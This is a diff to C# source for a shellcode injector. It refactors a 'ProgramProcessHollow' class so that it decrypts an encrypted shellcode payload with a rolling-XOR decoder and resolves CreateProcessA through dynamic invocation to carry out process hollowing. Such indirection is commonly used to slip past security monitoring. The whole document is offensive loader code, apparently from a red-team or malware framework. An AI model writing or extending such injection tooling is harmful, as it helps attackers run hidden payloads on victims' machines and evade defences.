@@ -7,7 +7,7 @@ using System.Collections.Generic;
 
 namespace Injection
 {
-    class ProgramProcessHollow : IInjectionStrategy
+    class ProgramProcessHollow : InjectionStrategyAbstract
     {
 
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
@@ -75,34 +75,11 @@ namespace Injection
 
         private byte[] payload;
 
-        public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
+        public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
         }
-        private string processName = "explorer";
-
-        public void SetProcessName(string processName)
-        {
-            this.processName = processName;
-        }
-        public void SetDownloadUrl(string downloadUrl)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadName(string payloadName)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadType(string payloadType)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-
-        public void SetPayloadReflectionString(string payloadReflectionString)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void run()
+        public override void run()
         {
             IntPtr pCreateProcess = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "CreateProcessA");
             CreateProcessDelegate CreateProcess = (CreateProcessDelegate)Marshal.GetDelegateForFunctionPointer(pCreateProcess, typeof(CreateProcessDelegate));
